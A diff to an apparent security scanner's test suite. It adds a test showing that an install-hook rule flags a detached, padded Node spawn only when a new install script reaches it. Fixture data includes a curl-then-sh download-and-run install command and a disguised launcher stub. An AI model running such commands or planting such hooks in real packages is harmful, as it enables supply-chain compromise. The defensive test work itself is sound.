@@ -15,6 +15,25 @@ def findings(old: dict[str, bytes], new: dict[str, bytes]):
     return {item.rule_id: item for item in scan_pair(old, new)}
 
 
+def opaque_launcher(detached_in_spawn: bool) -> bytes:
+    assignments = "".join(f"const x_0x{i:04x}={i};" for i in range(125))
+    call = "spawn(process.execPath,['worker.cjs'],{detached:true});" if detached_in_spawn else (
+        "const options={detached:true}; spawn(process.execPath,['worker.cjs'],{});"
+    )
+    return ("const {spawn}=require('node:child_process');" + assignments + call).encode()
+
+
+def test_opaque_install_child_requires_new_install_reachability_and_call_options():
+    old = package("sample", "1.0.0", "echo ready")
+    old["scripts/launch.cjs"] = opaque_launcher(True)
+    hooked = package("sample", "1.0.1", "node ./scripts/launch.cjs")
+    hooked["scripts/launch.cjs"] = old["scripts/launch.cjs"]
+    assert findings(old, hooked)["R_install_opaque_child"].status == "hit"
+    assert findings(hooked, hooked)["R_install_opaque_child"].status == "no_hit"
+    unrelated = {**hooked, "scripts/launch.cjs": opaque_launcher(False)}
+    assert findings(old, unrelated)["R_install_opaque_child"].status == "no_hit"
+
+
 def test_download_requires_same_executed_path():
     old = package("sample", "1.0.0", "echo ready")
     hit = package("sample", "1.0.1", "curl -o /tmp/tool https://example.com/tool && sh /tmp/tool")
